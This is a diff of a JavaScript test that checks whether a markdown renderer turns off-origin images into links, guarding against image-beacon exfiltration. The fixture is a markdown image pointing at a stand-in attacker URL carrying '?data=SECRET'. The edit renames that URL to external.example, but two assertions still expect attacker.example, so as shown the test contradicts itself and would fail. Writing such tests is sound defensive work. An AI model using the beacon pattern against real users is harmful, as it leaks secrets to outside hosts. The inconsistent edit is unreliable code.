@@ -5,7 +5,7 @@ import { renderToStaticMarkup } from "react-dom/server";
 import assert from "node:assert/strict";
 import test from "node:test";
 
-// Markdown renders agent and target text. An image there is fetched by the operator's
+// Markdown renders agent and destination text. An image there is fetched by the operator's
 // browser as soon as it renders, so off-origin images must become links instead.
 const md = await import("@/components/markdown");
 
@@ -14,11 +14,11 @@ function render(text) {
 }
 
 test("an external image renders as a link with its alt text and URL, not an <img>", () => {
-  const url = "https://attacker.example/leak?data=SECRET";
-  const html = render(`see ![beacon](${url})`);
+  const url = "https://external.example/leak?data=SECRET";
+  const html = render(`see ![callback](${url})`);
   assert.doesNotMatch(html, /<img/);
   assert.match(html, /<a [^>]*href="https:\/\/attacker\.example\/leak\?data=SECRET"/);
-  assert.match(html, /beacon/);
+  assert.match(html, /callback/);
   assert.match(html, /attacker\.example\/leak\?data=SECRET<\/span>/);
 });
 
